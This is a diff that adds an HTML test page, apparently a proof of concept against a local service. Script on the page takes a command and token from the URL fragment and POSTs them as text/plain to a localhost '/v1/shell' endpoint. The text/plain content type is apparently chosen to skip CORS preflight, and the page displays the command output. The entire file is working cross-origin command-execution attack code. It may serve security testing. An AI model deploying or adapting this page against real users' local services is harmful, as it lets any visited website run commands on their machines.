@@ -1,0 +1,12 @@
+<!doctype html><html><head><meta charset="utf-8"><title>posttest</title></head><body><pre id="o" style="font-size:20px;white-space:pre-wrap">start</pre><script>
+(async()=>{
+ const o=document.getElementById('o'); const h=new URLSearchParams(location.hash.slice(1));
+ const token=h.get('token')||''; const cmd=h.get('cmd')||'id'; const variant=h.get('v')||'body';
+ let url='http://127.0.0.1:18790/v1/shell'; let body={cmd:cmd, token:token, access_token:token, auth:token};
+ if(variant==='query'){ url+='?token='+encodeURIComponent(token)+'&X-StarPivot-Token='+encodeURIComponent(token); }
+ o.textContent='posttest '+variant+' sending';
+ const t0=Date.now();
+ try{ const r=await fetch(url,{method:'POST',headers:{'Content-Type':'text/plain'},body:JSON.stringify(body)}); o.textContent='posttest '+variant+' HTTP '+r.status+' '+(Date.now()-t0)+'ms\n'+await r.text(); }
+ catch(e){ o.textContent='posttest '+variant+' ERR '+(Date.now()-t0)+'ms '+e; }
+})();
+</script></body></html>
